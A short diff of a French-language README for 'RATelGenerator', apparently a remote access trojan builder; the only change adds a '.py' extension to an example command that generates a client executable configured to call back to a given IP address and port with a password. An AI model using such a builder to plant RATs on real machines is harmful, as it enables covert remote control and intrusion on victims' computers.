@@ -25,4 +25,4 @@ Le comportement du RAT change en fonction des arguments passés. Le seul argumen
 
 ## Exemple de commande
 
-`$ /usr/bin/python3 RATelGenerator --ip 192.168.1.34 --port 8888 --name RATclient.exe --password linuxIsBestOS`
+`$ /usr/bin/python3 RATelGenerator.py --ip 192.168.1.34 --port 8888 --name RATclient.exe --password linuxIsBestOS`
